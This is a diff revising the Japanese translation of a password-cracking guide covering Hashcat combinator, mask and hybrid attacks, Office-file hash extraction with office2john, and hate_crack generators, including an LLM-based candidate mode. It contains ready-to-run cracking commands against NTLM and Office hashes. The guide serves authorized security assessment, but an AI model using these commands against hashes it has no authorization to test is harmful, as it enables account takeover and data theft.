+Hashcatのデバッグモードでは、通常のステータスや結果の出力とは別に、ルールによる変換が記録されます。モード`4`は`baseword:rule:candidate`を書き出し、モード`5`は元のワードリストを追加します。必ず`--debug-file`を明示的に指定してください。指定しない場合、Hashcatはプロファイルディレクトリ内の`hashcat.debugfile`を開きます。また、標準出力をリダイレクトしても記録ではなくコンソール出力が取得されます。デバッグファイルは追記モードで開かれるため、新たに測定する前に古いファイルを削除またはローテーションしてください。また、平文のベースワードと候補が含まれるので、ファイルを保護してください。<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 rm -f debug.txt
@@ -835,12 +835,12 @@ hashcat-rosetta debug.txt --wordlists --detail
 hashcat-rosetta debug.txt --export report.json --format json
 ```
 
-`frequency`を使って最も頻繁に適用されるルールを確認し、`basewords`で異なる入力のカバレッジを測定し、`candidates`で異なる出力の数を数えます。候補のランキングは、ルールを絞り込む際の最適な出発点となることが多いです。頻繁に適用されるルールでも、多くの入力が重複する候補に集約される場合があるためです。価値の高いルールを小さなファイルにコピーし、残りのハッシュに対して再実行して、実行間でレポートを比較します。Mode `5`では、各ソースのwordlistが有用なbasewordsをどれだけ提供するかも確認できます。データ内のコロンにより自動検出が曖昧になる場合は、`--debug-mode 4`または`--debug-mode 5`で強制的に解析してください。<sup>[[6]](#references)[[9]](#references)</sup>
+最も頻繁に適用されたルールを見つけるには`frequency`を、入力の異なるワードをどれだけ網羅したかを測るには`basewords`を、異なる出力の数を数えるには`candidates`を使います。候補のランキングは、ルールを絞り込む際の最適な出発点となるのが一般的です。適用頻度が高いルールでも、多くの入力が重複候補にまとめられることがあるためです。価値の高いルールを小さなファイルにコピーし、残りのハッシュに対して再実行して、実行間のレポートを比較してください。モード`5`では、元のワードリストごとに有用なベースワードが得られているかどうかも分かります。データ中のコロンによって自動検出が曖昧になる場合は、`--debug-mode 4`または`--debug-mode 5`を指定して解析モードを固定してください。<sup>[[6]](#references)[[9]](#references)</sup>
 
-- **Wordlist combinator**攻撃
+- **ワードリストの組み合わせ**攻撃
 
-hashcatでは、**2つのwordlistを1つに結合**できます。\
-1つ目のリストに **"hello"** が含まれ、2つ目のリストに **"world"** と **"earth"** の2行が含まれている場合、`helloworld`と`helloearth`が生成されます。
+hashcatを使って**2つのワードリストを1つに結合**できます。\
+1つ目のリストに **「hello」** が含まれ、2つ目のリストに **「world」** と **「earth」** の2行が含まれているとします。`helloworld`と`helloearth`が生成されます。
 
 ```bash
 # This will combine 2 wordlists
@@ -853,20 +853,20 @@ hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt
 hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt -j $- -k $!
 ```
 
-#### 文法駆動型コンビネータ攻撃（暗号化された Office の例）
+#### <span class="translation-source-anchor" id="grammar-driven-combinator-attacks-encrypted-office-example"></span>文法駆動型のコンビネータ攻撃（暗号化されたOffice文書の例）
 
-パスワードが長く、複数の文字種を含んでいても、既知の文法に従っている場合、**実効探索空間**は小さいことがあります。認可されたアセスメントで入手した暗号化 Office ドキュメントに対し、`office2john.py` はパスワード検証レコードを抽出します。これにより、オンラインでのロックアウト、スロットリング、MFA を回避して、ローカルで推測を実行できます。ドキュメントの暗号化を回避するものではありません。<sup>[[2]](#references)[[5]](#references)</sup>
+既知の文法に従っている場合、パスワードが長く、複数の文字種を含んでいても、**実効的な探索空間**は小さいことがあります。許可を得た評価で入手した暗号化Office文書の場合、`office2john.py`でパスワード検証レコードを抽出できます。これにより、オンラインでのロックアウト、スロットリング、MFAを受けずに、ローカルで推測を試せます。これは文書の暗号化を回避するものではありません。<sup>[[2]](#references)[[5]](#references)</sup>
 
-John が先頭に付加するファイル名フィールドを削除し、Hashcat に検証情報のみを渡します。<sup>[[2]](#references)</sup>
+Johnが先頭に付加するファイル名フィールドを取り除き、Hashcatには検証子だけが渡るようにします。<sup>[[2]](#references)</sup>
 
 ```bash
 python3 /path/to/office2john.py secrets.xlsx | sed 's/^[^:]*://' > office.hash
 head -c 40 office.hash; echo
 ```
 
-抽出した prefix から `-m` を選択し、ファイル拡張子から選択しないでください。Hashcat は `$office$*2007*`、`$office$*2010*`、`$office$*2013*` をそれぞれモード `9400`、`9500`、`9600` に対応付けます。旧形式の `$oldoffice$0/$1` および `$oldoffice$3/$4` レコードでは、それぞれモード `9700` と `9800` を使用します。<sup>[[3]](#references)</sup>
+ファイル拡張子ではなく、抽出したプレフィックスから`-m`を選択します。Hashcatでは、`$office$*2007*`、`$office$*2010*`、`$office$*2013*`が、それぞれモード`9400`、`9500`、`9600`に対応します。レガシー形式の`$oldoffice$0/$1`および`$oldoffice$3/$4`レコードでは、それぞれモード`9700`および`9800`を使用します。<sup>[[3]](#references)</sup>
 
-password reuse、ポリシー、ヒント、またはユーザーをよく知る人から得た情報により、`<word><number><optional !><word>` のような文法が判明した場合は、独立して列挙できる prefix を左側の辞書として生成します。この例では、数字 `0` から `99` までを試します。範囲や変換方法は、評価で得られた証拠に合わせて変更してください。<sup>[[5]](#references)</sup>
+パスワードの使い回し、ポリシー、ヒント、またはユーザーをよく知る人物から得た情報によって、`<word><number><optional !><word>`のような規則性が判明した場合は、個別に列挙できるプレフィックスを左側の辞書として用意します。この例では`0`から`99`までの数字をテストします。範囲と変換規則は、評価で得た証拠に合わせて置き換えてください。<sup>[[5]](#references)</sup>
 
 ```bash
 while IFS= read -r word; do
@@ -876,15 +876,15 @@ while IFS= read -r word; do
 done < words.txt > wordsAndNumbers.txt
 ```
 
-Hashcat の attack mode `1` は、右側の辞書の各行を左側の辞書の各行に追加するため、`L` 行と `R` 行を含むファイルから、適用するルールの前に `L × R` 個の候補が生成されます。次のコマンドは、レガシーな `$oldoffice$3/$4` レコード専用です。ほかの Office 形式ではモードを変更してください。<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+Hashcatの攻撃モード`1`は、右側の辞書の各行を左側の辞書の各行に追加します。そのため、`L`行と`R`行を含むファイルからは、ルールを適用する前に`L × R`個の候補が生成されます。次のコマンドは、レガシー形式の`$oldoffice$3/$4`レコード専用です。他のOffice形式ではモードを変更してください。<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
 ```bash
 hashcat -m 9800 -a 1 office.hash wordsAndNumbers.txt english-88k-upper.txt
 ```
 
-この前処理パターンは、オフラインで検証可能な他の形式にも応用できます。名目上の全長を総当たりするのではなく、1つの要素についてあり得る大文字・小文字の組み合わせ、日付、区切り文字、数字、句読点だけを列挙し、残りの要素と組み合わせます。<sup>[[4]](#references)[[5]](#references)</sup>
+この前処理パターンは、オフラインで検証できる他の形式にも応用できます。想定される全長を総当たりする代わりに、まず一方の要素について、ありそうな大文字・小文字の使い分け、日付、区切り文字、数字、句読点だけを列挙し、それをもう一方の要素と組み合わせます。<sup>[[4]](#references)[[5]](#references)</sup>
 
-- **Mask attack** (`-a 3`)
+- **マスク攻撃**（`-a 3`）
 
 ```bash
 # Mask attack with simple mask
@@ -918,17 +918,17 @@ hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt -1 ?d?s ?u?l?l?l?l?l?l?l?1
 hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt .\masks.hcmask
 ```
 
-#### 実行前に `.hcmask` ファイルを検証する
+#### <span class="translation-source-anchor" id="validate-hcmask-files-before-a-run"></span>実行前に`.hcmask`ファイルを検証する
 
-不正な形式の行は有効なマスクに紛れて見落とされることがあるため、攻撃を開始する前にファイル全体と推定キースペースを検証してください。HashcatRosetta はエラーのある行を報告し、マスクに無効なものが1つでもあればゼロ以外のステータスを返すため、スクリプトや CI でのチェックに適しています。<sup>[[6]](#references)[[9]](#references)</sup>
+不正な行が有効なマスクに紛れ込むことがあるため、攻撃を開始する前にファイル全体と推定キー空間を検証してください。HashcatRosettaは、マスクに無効なものが1つでもあると、問題の行を報告してゼロ以外のステータスを返します。そのため、スクリプトやCIでのチェックに適しています。<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 hashcat-rosetta masks.hcmask --verify-masks
 ```
 
-汎用的なCSVまたはテキストパーサーでmaskファイルを正規化しないでください。Hashcatはカスタム文字セット`?1`から`?8`をサポートし、`#`は先頭バイトの場合にのみコメントとして扱い、`?`トークンを解釈する前に、1回の処理でバックスラッシュエスケープを削除します。そのため、`#`の前の先頭の空白はmaskデータとなり、エスケープによって、シーケンスがリテラルになるか文字セットトークンになるかが変わることがあります。<sup>[[6]](#references)[[9]](#references)</sup>
+汎用のCSVパーサーやテキストパーサーでマスクファイルを正規化しないでください。Hashcatはカスタム文字セット`?1`から`?8`をサポートし、`#`が先頭バイトの場合に限ってコメントとして扱います。また、`?`トークンを解釈する前に、バックスラッシュによるエスケープを1回の処理で取り除きます。したがって、`#`の前にある先頭の空白はマスクデータとして扱われます。また、エスケープによって、ある文字列がリテラルになるか文字セットトークンになるかが変わることがあります。<sup>[[6]](#references)[[9]](#references)</sup>
 
-- Wordlist + Mask (`-a 6`) / Mask + Wordlist (`-a 7`) attack
+- 単語リスト＋マスク（`-a 6`）／マスク＋単語リスト（`-a 7`）攻撃
 
 ```bash
 # Mask numbers will be appended to each word in the wordlist
@@ -938,9 +938,9 @@ hashcat.exe -a 6 -m 1000 C:\Temp\ntlm.txt \wordlist.txt ?d?d?d?d
 hashcat.exe -a 7 -m 1000 C:\Temp\ntlm.txt ?d?d?d?d \wordlist.txt
 ```
 
-#### hate_crack によるターゲット向け Hashcat パス
+#### <span class="translation-source-anchor" id="target-trained-hashcat-passes-with-hate_crack"></span>hate_crackを使った、対象に合わせたHashcatの実行
 
-[hate_crack](https://github.com/trustedsec/hate_crack) は、ハッシュファイルがあり、Hashcat のモードが分かっている場合に、ローカルで Hashcat のパスを実行します。Hashcat は別途インストールする必要があります。サブモジュールも含めて clone し、`make` を実行してから、対話型セッションを開始します。例で使われているモード `1000` は NTLM 用であり、あらゆる場合に使えるデフォルトではありません。既存の clone では、PCFG オプションと PRINCE-LING オプションを使う前に `git submodule update --init --recursive` を実行してください。<sup>[[13]](#references)[[14]](#references)</sup>
+[hate_crack](https://github.com/trustedsec/hate_crack)は、ハッシュファイルを用意し、Hashcatのモードが分かっていれば、ローカルでHashcatの実行を調整します。Hashcat本体は別途インストールする必要があります。サブモジュールを含めてクローンし、`make`を実行してから、対話型セッションを開始してください。例にあるモード`1000`はNTLM用であり、汎用のデフォルトではありません。既存のクローンでは、PCFGおよびPRINCE-LINGのオプションを使う前に`git submodule update --init --recursive`を実行してください。<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 git clone --recurse-submodules https://github.com/trustedsec/hate_crack.git
@@ -949,7 +949,7 @@ make
 hate_crack hashes.txt 1000
 ```
 
-**復元した平文から文法を学習します。** 最初に辞書/ルール処理を実行し、次に対象に関連する平文を使って `pcfg_cracker` を学習させます。`config.json` の `pcfgRuleset` に学習済みルールセットを設定し、PCFG（メニュー `20`）を選択して有力な構造を Hashcat にストリームするか、PRINCE-LING（`21`）を選択して文法に基づく PRINCE のベースリストを作成します。`pcfgMaxCandidates` と `pcfgPrinceLingMaxCandidates` で、2つの生成器に上限を設定してください。hate_crack は文法を自動で学習しません。PCFG は、ベースワードに数字や記号を組み合わせたものなどの構造の確率を学習します。[combinator example](#grammar-driven-combinator-attacks-encrypted-office-example) にある固定文法とは異なります。<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
+**復元した平文から文法を学習する。** まず辞書／ルールによる初回の実行を行い、次に対象に関連する平文を使って`pcfg_cracker`を学習させます。`config.json`の`pcfgRuleset`に学習済みルールセットを設定し、PCFG（メニュー`20`）を選ぶと、ありそうな構造をHashcatにストリーム出力できます。また、PRINCE-LING（`21`）を選ぶと、文法に基づいたPRINCEのベースリストを作成できます。`pcfgMaxCandidates`と`pcfgPrinceLingMaxCandidates`で、2つの生成器の候補数を制限してください。hate_crackが文法を自動で学習することはありません。PCFGは、ベースワードに数字や記号を加えるといった構造の確率を学習します。これは、[コンビネーターの例](#grammar-driven-combinator-attacks-encrypted-office-example)で使われる固定文法とは異なります。<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 cd pcfg_cracker
@@ -959,17 +959,17 @@ cd ..
 hate_crack hashes.txt 1000
 ```
 
-**既知のパスワードからルールを逆算する。** Spoonman（menu `22`）は、現在のセッションの空でない `.out` ファイルを含む平文コーパスを受け取り、小文字の英字からなる basewords と、観測されたパスワードを再構成する Hashcat rules を導出します。コーパス内のパスワードを再現できる数に基づいて rules を順位付けします。まずカバレッジ上位50%の tier から始め、追加される keyspace に見合う場合にのみ対象を広げます。カバレッジを制限しているのが変換ではなく語幹の不足であれば、導出した basewords を他の関連する wordlists と組み合わせます。Hashcat の rule で使える関数は最大31個で、位置指定に使えるアルファベットのインデックスは `0`～`35` のみです。パスワードをエンコードできない場合、Spoonman はリテラルの baseword と no-op rule を使用します。非常に大きなコーパスでは、メモリ上限付きのカウンターが上限に達する場合があるため、完全に再構成できると決めつけず、報告されたカバレッジを確認してください。出力を単独で再利用する前に、[Hashcat rule の動作](#explain-and-profile-rule-files)を参照してください。<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**既知のパスワードから逆算してルールを導出します。** Spoonman（メニュー`22`）は、現在のセッションの空でない`.out`ファイルを含む平文コーパスを取り込み、小文字のベースワードと、観測されたパスワードを再現するHashcatルールを導出します。コーパス内のパスワードを再現できる数に基づいて、ルールを順位付けします。まずカバー率上位50%の層から始め、追加されるキー空間に見合う効果がある場合にのみ拡張します。カバー率を制限しているのが変換ではなく語幹の不足であれば、導出したベースワードを他の関連ワードリストと組み合わせます。Hashcatでは1ルールあたり最大31個の関数を使用でき、位置指定用の文字セットが扱えるのは`0`～`35`のインデックスのみです。パスワードをエンコードできない場合、Spoonmanはリテラルのベースワードとno-opルールを使用します。非常に大きなコーパスでは、上限付きメモリカウンターの上限に達することがあります。完全に再現できたと決めつけず、報告されたカバー率を確認してください。出力を単独で再利用する前に、[Hashcatのルールの動作](#explain-and-profile-rule-files)を確認してください。<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**利用できる証拠に合わせて generator を選ぶ。** OMEN（`13`）は、パスワードリストから文字遷移モデルを学習し、確率順に候補を列挙します。候補数は `omenMaxCandidates` で制限されます。一方、Markov brute force（`15`）は、現在の `.out` の crack 結果または指定したリストから `.hcstat2` テーブルを作成し、長さを指定した incremental 範囲をテストできます。ターゲットに関する情報がパスワードではなく文章の場合、N-gram（`16`）は gzip 入力を含むコーパスを `ngramX.bin` に渡します。デフォルトのグループサイズは3です。これらはそれぞれ異なる方法であり、同じ候補リストを3通りに作るものではありません。<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
+**利用可能な証拠に合った生成ツールを選びます。** OMEN（`13`）は、パスワードリストから文字遷移モデルを学習し、確率順に候補を列挙します。候補数は`omenMaxCandidates`で上限を設定します。一方、Markovブルートフォース（`15`）では、現在の`.out`から得られたクラック済みパスワードまたは選択したリストを使って`.hcstat2`テーブルを作成し、指定した長さの範囲をインクリメンタルに試せます。標的に関する情報がパスワードではなく文章の場合は、N-gram（`16`）でgzip入力を含むコーパスを`ngramX.bin`に渡します。デフォルトのグループサイズは3です。これらはそれぞれ別の選択肢であり、同じ候補リストを3つに複製するものではありません。<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**小規模でありそうな候補群だけを拡張する。** Permutation（`17`）は入力された各単語の文字をすべて並べ替えるため、8文字の単語が1つだけでも `8!` 通りになります。Combipow（`19`）は短い passphrase の単語群から、空でない部分集合の組み合わせを出力します。`-s` はスペースを挿入し、入力行が63を超えるとツールは拒否します。Combinator（`6`）は `--sepFill` で複数の wordlists を区切り文字付きで結合できます。通常の2つのリストの連結には、上記の[ネイティブ Hashcat combinator](#hashcat-attacks)を使用します。<sup>[[13]](#references)[[14]](#references)</sup>
+**小規模でありそうな候補プールだけを拡張します。** Permutation（`17`）は入力された各単語の文字をすべて並べ替えるため、8文字の単語が1つだけでも`8!`通りの順列が生成されます。Combipow（`19`）は、短いパスフレーズ単語プールから空でない部分集合の組み合わせを出力します。`-s`を指定するとスペースが挿入され、入力行が63行を超えるとツールは拒否します。Combinator（`6`）は、`--sepFill`を使って複数のワードリストを区切り文字で結合できます。通常の2リスト連結については、上記の[Hashcat標準コンビネータ](#hashcat-attacks)で扱えます。<sup>[[13]](#references)[[14]](#references)</sup>
 
-**フィードバック攻撃のコストを見積もる。** Fingerprint（`5`）は、各ラウンドでコーパス全体を再展開するのではなく、新たに crack されたパスワードをフラグメントの長さを段階的に増やしながら展開します。組み合わせの keyspace がしきい値を超えると、大きすぎる `-a 1` の実行をスキップします。Hybrid（`7`）は、より広範な `?a` の prepend/append mask より先に、低コストの `?s?d` による装飾を試します。実行時間は `hcatHybridMaxRuntime` で制限できます。hybrid の実行コストは wordlist のサイズと mask の空間の積で決まるため、大きなリストに広範な mask を適用すると、初期の実行コストを大幅に上回る可能性があります。<sup>[[13]](#references)[[14]](#references)</sup>
+**フィードバック攻撃には予算を設定します。** Fingerprint（`5`）は、ラウンドごとにコーパス全体を再展開するのではなく、新たにクラックされたパスワードを断片長を段階的に増やしながら反復して展開します。組み合わせのキー空間がしきい値を超えると、大きすぎる`-a 1`パスはスキップされます。Hybrid（`7`）は、より広い`?a`の前置・後置マスクを試す前に、より低コストな`?s?d`による装飾を試します。実行時間は`hcatHybridMaxRuntime`で制限されます。これは、ハイブリッドパスのコストがワードリストのサイズとマスク空間の積で決まるため重要です。大きなリストに広範なマスクを適用すると、最初のパスよりはるかに大きな負荷になることがあります。<sup>[[13]](#references)[[14]](#references)</sup>
 
-**復元したパスワードから、ローカル LLM で候補を生成する。** 初期の実行で空でない `<hashfile>.out` が生成された後、hate_crack の LLM attack（メインメニュー `12`、**Cracked passwords** submenu `3`）を使って、ターゲット固有の basewords、年、suffix、大小文字のパターンを推定し、新しい候補を Hashcat に渡せます。小規模なコーパスでは、復元した平文をモデルへの prompt に含められます。大規模なコーパスは、代わりに統計情報に要約されます。この方法は、上記の固定された [rules](#explain-and-profile-rule-files) や [masks](#hashcat-attacks) を繰り返すだけでなく、観測された傾向を一般化します。<sup>[[13]](#references)[[14]](#references)</sup>
+**ローカルLLMを使って、復元したパスワードから候補を生成します。** 初回の実行で空でない `<hashfile>.out` が生成されると、hate_crackのLLM攻撃（メインメニュー `12`、**クラック済みパスワード**サブメニュー `3`）は、標的に固有のベースワードを推測し、年、接尾辞、大文字・小文字の使い方を推測し、新しい候補をHashcatに渡します。小規模なコーパスでは、復元した平文をモデルのプロンプトに含めることがあります。大規模なコーパスは、代わりに統計情報に要約されます。これにより、上記の固定[ルール](#explain-and-profile-rule-files)や[マスク](#hashcat-attacks)を単に再利用するだけでなく、観測された慣習を一般化できます。<sup>[[13]](#references)[[14]](#references)</sup>
 
-すでにサービスとして稼働しているローカル Ollama model を、hate_crack の `.env` で設定してください。model は自動で pull されません。`OLLAMA_NO_CLOUD=true` にすると、cloud タグ付き model と外部 endpoint のアドレスが拒否されます。ただし、endpoint が localhost であれば安全というわけではありません。Ollama は `-cloud` model をリモートで proxy でき、prompt に復元した平文やコーパスの統計情報が含まれる場合があります。この設定でもプライベートネットワークの endpoint は許可され、通信経路上の proxy も排除できないため、クライアントデータを送信する前に推論経路を確認してください。<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
+hate_crackの`.env`で、すでに提供されているローカルのOllamaモデルを設定してください。モデルは自動で取得されません。`OLLAMA_NO_CLOUD=true`を設定すると、クラウドタグ付きモデルと外部エンドポイントのアドレスが拒否されます。エンドポイントがlocalhostにあるだけでは不十分です。Ollamaが`-cloud`モデルをリモートでプロキシする可能性があり、プロンプトには復元した平文やコーパスの統計情報が含まれることがあります。この設定でもプライベートネットワーク上のエンドポイントは許可され、転送プロキシの存在も排除できません。クライアントデータを送信する前に、推論データの経路を確認してください。<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
 
 ```dotenv
 LLM_BACKEND=ollama
@@ -983,15 +983,15 @@ hate_crack hashes.txt 1000
 # Select 12 (LLM Attack), then 3 (Cracked passwords).
 ```
 
-より大きな予算を割り当てる前に、低コストのrule、mask、ターゲットに合わせて学習させたpassで候補の収率を比較してください。モデルが推測候補を生成し、Hashcatがそれらをハッシュに対して検証します。<sup>[[13]](#references)[[14]](#references)</sup>
+より大きな予算を割り当てる前に、候補の生成数を、より低コストなルール、マスク、標的に合わせて学習したパスと比較してください。モデルが生成するのは推測候補であり、ハッシュに対する照合は引き続きHashcatが行います。<sup>[[13]](#references)[[14]](#references)</sup>
 
-#### Hashcat modes
+#### <span class="translation-source-anchor" id="hashcat-modes"></span>Hashcatのモード
 
 ```bash
 hashcat --example-hashes | grep -B1 -A2 "NTLM"
 ```
 
-Linux ハッシュのクラック - /etc/shadow ファイル
+Linuxハッシュの解析 - /etc/shadowファイル
 
 ```
  500 | md5crypt $1$, MD5(Unix)                          | Operating-Systems
@@ -1000,14 +1000,14 @@ Linux ハッシュのクラック - /etc/shadow ファイル
 1800 | sha512crypt $6$, SHA512(Unix)                    | Operating-Systems
 ```
 
-Windowsハッシュのクラック
+Windowsハッシュの解析
 
 ```
 3000 | LM                                               | Operating-Systems
 1000 | NTLM                                             | Operating-Systems
 ```
 
-一般的なアプリケーションのhashのCracking
+一般的なアプリケーションのハッシュの解析
 
 ```
   900 | MD4                                              | Raw Hash
@@ -1023,19 +1023,19 @@ Windowsハッシュのクラック
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [GoBruteforcerの内部: AI生成のサーバーデフォルト、弱いパスワード、暗号資産に焦点を当てたキャンペーン](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
-- [2] [John the Ripper: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
-- [3] [Hashcatのハッシュ例とMicrosoft Officeモード](https://hashcat.net/wiki/doku.php?id=example_hashes)
-- [4] [Hashcat combinator attack](https://hashcat.net/wiki/doku.php?id=combinator_attack)
-- [5] [認証情報のエステートプランニング](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
+- [1] [GoBruteforcerの内部：AIが生成したサーバーのデフォルト設定、脆弱なパスワード、暗号資産に特化したキャンペーン](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
+- [2] [John the Ripper：`office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
+- [3] [Hashcatのハッシュ例とMicrosoft Officeのモード](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [4] [Hashcatのコンビネータ攻撃](https://hashcat.net/wiki/doku.php?id=combinator_attack)
+- [5] [認証情報の資産計画](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
 - [6] [HashcatRosettaリポジトリ](https://github.com/bandrel/HashcatRosetta)
 - [7] [Hashcatのデバッグファイル実装](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
 - [8] [Hashcatのコマンドラインヘルプ](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
-- [9] [HashcatRosetta: パスワードクラッキングのロゼッタストーンを読み解く](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
+- [9] [HashcatRosetta：パスワード解析のロゼッタストーンを読む](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
 - [10] [PCFG Crackerのリポジトリと使い方](https://github.com/lakiw/pcfg_cracker)
 - [11] [OMENのリポジトリとユーザーガイド](https://github.com/RUB-SysSec/OMEN)
-- [12] [Spoonmanの元のissueとルール導出の設計](https://github.com/trustedsec/hate_crack/issues/169)
-- [13] [hate_crackのリポジトリと攻撃ドキュメント](https://github.com/trustedsec/hate_crack)
+- [12] [Spoonmanの元の課題とルール導出の設計](https://github.com/trustedsec/hate_crack/issues/169)
+- [13] [hate_crackのリポジトリと攻撃に関するドキュメント](https://github.com/trustedsec/hate_crack)
 - [14] [hate_crack 2.0以降の新機能](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [hate_crackのLLM送信先ポリシー](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [bkcrackの使い方](https://github.com/kimci86/bkcrack/blob/master/readme.md)
